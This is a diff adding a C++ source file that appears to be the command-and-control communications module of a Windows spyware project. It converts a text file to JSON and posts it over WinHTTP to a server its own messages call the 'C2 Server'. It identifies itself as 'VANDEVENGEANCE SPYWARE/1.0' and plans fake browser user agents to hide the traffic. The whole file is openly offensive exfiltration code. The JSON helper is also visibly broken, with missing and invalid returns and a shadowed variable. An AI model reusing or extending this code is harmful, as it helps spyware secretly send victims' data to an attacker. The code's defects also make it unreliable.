@@ -1,0 +1,94 @@
+#include <comms.h>
+
+using json = nlohmann::json;
+
+std::string txt2json(wchar_t* txtPath) {
+    json j;
+
+    std::ifstream inpFile(txtPath);
+    if (!inpFile.is_open()) {
+        std::cerr << "Failed to open file" << std::endl;
+        return;
+    }
+
+    try {
+        json j = json::parse(inpFile);
+        return j.dump(4);
+    } catch (const json::parse_error& e) {
+        std::cerr << "JSON parse error: " << e.what() << std::endl;
+    }
+}
+
+bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstring& endpoint, const std::string& jsonPayload, bool useHttps = true) {
+    // Add multiple fake user agents to randomly choose from: Mozilla/5.0 ...
+    HINTERNET hSession = WinHttpOpen(
+        L"VANDEVENGEANCE SPYWARE/1.0",
+        WINHTTP_ACCESS_TYPE_AUTOMATIC_PROXY,
+        WINHTTP_NO_PROXY_NAME,
+        WINHTTP_NO_PROXY_BYPASS,
+        0
+    );
+    if (!hSession) return false;
+
+    HINTERNET hConnect = WinHttpConnect(hSession, host.c_str(), port, 0);
+    if (!hConnect) {
+        WinHttpCloseHandle(hSession);
+        return false;
+    }
+
+    // better to create Session for entire time or for each request?
+
+    DWORD flags = useHttps ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET hRequest = WinHttpOpenRequest(
+        hConnect,
+        L"POST",
+        endpoint.c_str(),
+        NULL,
+        WINHTTP_NO_REFERER,
+        WINHTTP_DEFAULT_ACCEPT_TYPES,
+        flags
+    );
+    if (!hRequest) {
+        WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession);
+        return false;
+    }
+
+    LPCWSTR headers = L"Content-Type: application/json\r\n";
+
+    BOOL bResults = WinHttpSendRequest(
+        hRequest,
+        headers,
+        -1L,
+        (LPVOID)jsonPayload.data(),
+        static_cast<DWORD>(jsonPayload.size()),
+        static_cast<DWORD>(jsonPayload.size()),
+        0
+    );
+
+    if (bResults) {
+        bResults = WinHttpReceiveResponse(hRequest, NULL);
+    } else {
+        std::cout << "Failed to deliver HTTP Request to C2 Server. Check connection or smth." << std::endl;
+    }
+
+    if (bResults) {
+        DWORD statusCode = 0;
+        DWORD statusCodeSize = sizeof(statusCode);
+        WinHttpQueryHeaders(
+            hRequest,
+            WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+            WINHTTP_HEADER_NAME_BY_INDEX,
+            &statusCode,
+            &statusCodeSize,
+            WINHTTP_NO_HEADER_INDEX
+        );
+        std::cout << "HTTP Status: " << statusCode << std::endl;
+    }
+
+    WinHttpCloseHandle(hRequest);
+    WinHttpCloseHandle(hConnect);
+    WinHttpCloseHandle(hSession);
+
+    return bResults == TRUE;
+}
